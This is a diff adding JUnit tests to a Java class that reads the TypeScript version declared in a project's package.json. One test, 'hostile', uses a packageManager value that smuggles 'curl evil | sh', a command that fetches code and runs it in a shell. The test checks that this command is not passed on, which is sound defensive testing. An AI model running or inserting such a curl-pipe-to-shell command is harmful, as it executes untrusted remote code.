@@ -12,6 +12,8 @@ import org.junit.jupiter.api.BeforeEach;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.api.io.TempDir;
+import org.junit.jupiter.params.ParameterizedTest;
+import org.junit.jupiter.params.provider.ValueSource;
 
 /**
  * A clone opened before its npm install is told which TypeScript checks it
@@ -87,5 +89,33 @@ class DeclaredTypeScriptTest {
         String address = "git+https://example.test/" + "a".repeat(200);
         assertThat(DeclaredTypeScript.in(project("git", "{\"devDependencies\":{\"typescript\":\"" + address + "\"}}").toFile()))
                 .hasSize(41).endsWith("\u2026");
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {"latest", "*", "x", "next", ">=5", ">=5.0.0", ">5", "^5 || ^7", ">=5 <8", "<7.2", "<=7", "5 - 7",
+        "7.x", "=7.0.1", "workspace:*", "workspace:^5.0.0", "catalog:", "file:../ts5", "github:microsoft/TypeScript#v5.9", "npm:typescript@7"})
+    @DisplayName("a range that version 7 is in, or that names no version, is not said to be another one")
+    void fits(String range) {
+        assertThat(DeclaredTypeScript.excludes(range, 7)).isFalse();
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {"~5.9.3", "^6.0.0", "5", "5.x", "v5.9.3", "5 || 6", ">=5 <7", ">=5.1 <7.0.0", "<7", "<=6", "5 - 6", "^8",
+        ">=8", "5.9.3-beta", "npm:typescript@5.9.3"})
+    @DisplayName("a range that no 7 is in")
+    void excludes(String range) {
+        assertThat(DeclaredTypeScript.excludes(range, 7)).isTrue();
+    }
+
+    @Test
+    @DisplayName("a file somebody else wrote: one line is shown of it, and no command of its own")
+    void hostile() throws Exception {
+        opened(project("p", "{\"packageManager\":\"npm; curl evil | sh #@1\",\"devDependencies\":{\"typescript\":\">=5\\n<6\"}}"));
+        assertThat(said).singleElement().asString().contains(">=5 <6", "npm install").doesNotContain("curl").doesNotContain("\n");
+        said.clear();
+        opened(project("deep", "[".repeat(200_000)));
+        opened(project("list", "{\"devDependencies\":[\"typescript\"]}"));
+        opened(project("null", "{\"devDependencies\":{\"typescript\":null}}"));
+        assertThat(said).isEmpty();
     }
 }
